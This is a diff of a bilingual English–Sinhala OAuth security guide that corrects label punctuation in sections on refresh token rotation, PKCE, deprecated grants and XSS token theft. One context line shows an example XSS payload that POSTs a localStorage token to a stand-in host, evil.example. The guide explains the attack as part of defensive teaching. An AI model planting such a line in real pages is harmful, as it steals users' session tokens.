-- **What’s gone::** the implicit grant (tokens straight in the redirect URL) SHOULD NOT be used and the password grant MUST NOT be (RFC 9700 §2.1.2, §2.4); OAuth 2.1 omits both and makes PKCE the default (§10).
+- **Refreshing (RFC 6749 §6):** grant_type=refresh_token at the token endpoint. The BFF is a confidential client, so it also authenticates itself (RFC 10017 §6.1.2.2).
+- **Public clients need more,** because their refresh tokens are bearer tokens a script could steal. The authorization server (RFC 9700 §2.2.2, RFC 10017 §6.3.2.3) MUST rotate refresh tokens on each use or sender-constrain them; with rotation, if both the attacker and the app use the same token, the server sees the reuse and revokes the whole chain (RFC 9700 §4.14.2).
+- **A maximum lifetime:** the server MUST set one (or an idle expiry), and MUST NOT let rotation stretch it. With 10-minute access tokens and an 8-hour refresh token, the second refresh token lasts 7 h 50 min, and after 8 hours the user logs in again.
+- **What’s gone:** the implicit grant (tokens straight in the redirect URL) SHOULD NOT be used and the password grant MUST NOT be (RFC 9700 §2.1.2, §2.4); OAuth 2.1 omits both and makes PKCE the default (§10).
 
 **Example**
 
@@ -576,10 +576,10 @@ Cache-Control: no-store
 
 **මෙය වැඩ කරන හැටි**
 
-- **Refresh කරන එක (RFC 6749 §6)::** token endpoint එකේ grant_type=refresh_token. BFF එක confidential client එකක්, ඒ නිසා ඒක තමන්වත් authenticate කරනවා (RFC 10017 §6.1.2.2).
-- **Public clients ට තව දේවල් ඕනේ,:** මොකද ඒවායේ refresh tokens script එකකට හොරකම් කරන්න පුළුවන් bearer tokens. Authorization server එක (RFC 9700 §2.2.2, RFC 10017 §6.3.2.3) හැම පාවිච්චියකදීම refresh tokens rotate කරන්න, නැත්නම් sender-constrain කරන්න ඕනේ (MUST); rotation එක්ක, attacker සහ app එක දෙන්නම එකම token එක පාවිච්චි කළොත්, server එක ඒ නැවත පාවිච්චිය දැකලා මුළු chain එකම revoke කරනවා (RFC 9700 §4.14.2).
-- **උපරිම ආයු කාලයක්::** server එක එකක් set කරන්නම ඕනේ (MUST) (නැත්නම් idle expiry එකක්), rotation එකට ඒක දික් කරන්න දෙන්න බැහැ (MUST NOT). විනාඩි 10 access tokens සහ පැය 8 refresh token එකක් එක්ක, දෙවෙනි refresh token එක පැය 7 විනාඩි 50 යි, පැය 8 කට පස්සේ user ආයෙත් login වෙනවා.
-- **නැති වුණ දේවල්::** implicit grant එක (tokens කෙලින්ම redirect URL එකේ) පාවිච්චි කරන්න හොඳ නැහැ (SHOULD NOT), password grant එක පාවිච්චි කරන්නම බැහැ (MUST NOT) (RFC 9700 §2.1.2, §2.4); OAuth 2.1 දෙකම අයින් කරලා PKCE default කරනවා (§10).
+- **Refresh කරන එක (RFC 6749 §6):** token endpoint එකේ grant_type=refresh_token. BFF එක confidential client එකක්, ඒ නිසා ඒක තමන්වත් authenticate කරනවා (RFC 10017 §6.1.2.2).
+- **Public clients ට තව දේවල් ඕනේ,** මොකද ඒවායේ refresh tokens script එකකට හොරකම් කරන්න පුළුවන් bearer tokens. Authorization server එක (RFC 9700 §2.2.2, RFC 10017 §6.3.2.3) හැම පාවිච්චියකදීම refresh tokens rotate කරන්න, නැත්නම් sender-constrain කරන්න ඕනේ (MUST); rotation එක්ක, attacker සහ app එක දෙන්නම එකම token එක පාවිච්චි කළොත්, server එක ඒ නැවත පාවිච්චිය දැකලා මුළු chain එකම revoke කරනවා (RFC 9700 §4.14.2).
+- **උපරිම ආයු කාලයක්:** server එක එකක් set කරන්නම ඕනේ (MUST) (නැත්නම් idle expiry එකක්), rotation එකට ඒක දික් කරන්න දෙන්න බැහැ (MUST NOT). විනාඩි 10 access tokens සහ පැය 8 refresh token එකක් එක්ක, දෙවෙනි refresh token එක පැය 7 විනාඩි 50 යි, පැය 8 කට පස්සේ user ආයෙත් login වෙනවා.
+- **නැති වුණ දේවල්:** implicit grant එක (tokens කෙලින්ම redirect URL එකේ) පාවිච්චි කරන්න හොඳ නැහැ (SHOULD NOT), password grant එක පාවිච්චි කරන්නම බැහැ (MUST NOT) (RFC 9700 §2.1.2, §2.4); OAuth 2.1 දෙකම අයින් කරලා PKCE default කරනවා (§10).
 
 **උදාහරණය**
 
@@ -640,9 +640,9 @@ Finding someone’s parcel-locker number is no use without the PIN.
 
 **How it works**
 
-- **A public client has no secret,:** so without PKCE a leaked code is enough to get tokens (RFC 9700 §4.5).
-- **The challenge from step 2:** binds the code to whoever holds the verifier; the server MUST require it (RFC 9700 §2.1.1) and answers 400 with invalid_grant (RFC 7636 §4.6, RFC 6749 §5.2).
-- **How codes leak::** RFC 9700 §4.2–4.3 lists Referer headers and browser history.
+- **A public client has no secret,** so without PKCE a leaked code is enough to get tokens (RFC 9700 §4.5).
+- **The challenge from step 2** binds the code to whoever holds the verifier; the server MUST require it (RFC 9700 §2.1.1) and answers 400 with invalid_grant (RFC 7636 §4.6, RFC 6749 §5.2).
+- **How codes leak:** RFC 9700 §4.2–4.3 lists Referer headers and browser history.
 
 **Example**
 
@@ -662,9 +662,9 @@ HTTP/1.1 400 Bad Request
 
 **මෙය වැඩ කරන හැටි**
 
-- **Public client එකකට secret එකක් නැහැ,:** ඒ නිසා PKCE නැතුව leak වුණ code එකක් tokens ගන්න ඇති (RFC 9700 §4.5).
-- **පියවර 2 එකේ challenge එක:** code එක verifier එක තියෙන කෙනාට බඳිනවා; server එක ඒක ඉල්ලන්නම ඕනේ (MUST) (RFC 9700 §2.1.1), invalid_grant එක්ක 400 කියලා උත්තර දෙනවා (RFC 7636 §4.6, RFC 6749 §5.2).
-- **Codes leak වෙන විදිහ::** RFC 9700 §4.2–4.3 Referer headers සහ browser history ගැන කියනවා.
+- **Public client එකකට secret එකක් නැහැ,** ඒ නිසා PKCE නැතුව leak වුණ code එකක් tokens ගන්න ඇති (RFC 9700 §4.5).
+- **පියවර 2 එකේ challenge එක** code එක verifier එක තියෙන කෙනාට බඳිනවා; server එක ඒක ඉල්ලන්නම ඕනේ (MUST) (RFC 9700 §2.1.1), invalid_grant එක්ක 400 කියලා උත්තර දෙනවා (RFC 7636 §4.6, RFC 6749 §5.2).
+- **Codes leak වෙන විදිහ:** RFC 9700 §4.2–4.3 Referer headers සහ browser history ගැන කියනවා.
 
 **උදාහරණය**
 
@@ -720,9 +720,9 @@ Pass එක තිබ්බේ page එකේ සාක්කුවේ, pickpock
 
 **How it works**
 
-- **Injected script has the same rights as the app’s own code,:** and localStorage is readable by any script on the origin (RFC 10017 §5, §8.5).
-- **A stolen refresh token:** keeps working until it expires or the server spots reuse (§5.2.1).
-- **With the BFF:** there’s no token in the browser to take. The script can still call the BFF through the page while it’s open (§5.1.4), so preventing XSS (output encoding, CSP) still matters.
+- **Injected script has the same rights as the app’s own code,** and localStorage is readable by any script on the origin (RFC 10017 §5, §8.5).
+- **A stolen refresh token** keeps working until it expires or the server spots reuse (§5.2.1).
+- **With the BFF** there’s no token in the browser to take. The script can still call the BFF through the page while it’s open (§5.1.4), so preventing XSS (output encoding, CSP) still matters.
 
 **Example**
 
@@ -738,9 +738,9 @@ fetch("https://evil.example/c", { method: "POST", body: localStorage.getItem("to
 
 **මෙය වැඩ කරන හැටි**
 
-- **Inject කරපු script එකකට app එකේම code එකට තියෙන අයිතිම තියෙනවා,:** origin එකේ ඕනම script එකකට localStorage කියවන්න පුළුවන් (RFC 10017 §5, §8.5).
-- **හොරකම් කරපු refresh token එකක්:** expire වෙනකම්, නැත්නම් server එක නැවත පාවිච්චිය අල්ලගන්නකම් වැඩ කරනවා (§5.2.1).
-- **BFF එක එක්ක:** browser එකේ ගන්න token එකක් නැහැ. Page එක open කරලා තියෙද්දී script එකට page එක හරහා BFF එකට call කරන්න තාමත් පුළුවන් (§5.1.4), ඒ නිසා XSS වළක්වන එක (output encoding, CSP) තාමත් වැදගත්.
+- **Inject කරපු script එකකට app එකේම code එකට තියෙන අයිතිම තියෙනවා,** origin එකේ ඕනම script එකකට localStorage කියවන්න පුළුවන් (RFC 10017 §5, §8.5).
+- **හොරකම් කරපු refresh token එකක්** expire වෙනකම්, නැත්නම් server එක නැවත පාවිච්චිය අල්ලගන්නකම් වැඩ කරනවා (§5.2.1).
+- **BFF එක එක්ක** browser එකේ ගන්න token එකක් නැහැ. Page එක open කරලා තියෙද්දී script එකට page එක හරහා BFF එකට call කරන්න තාමත් පුළුවන් (§5.1.4), ඒ නිසා XSS වළක්වන එක (output encoding, CSP) තාමත් වැදගත්.
 
 **උදාහරණය**
 
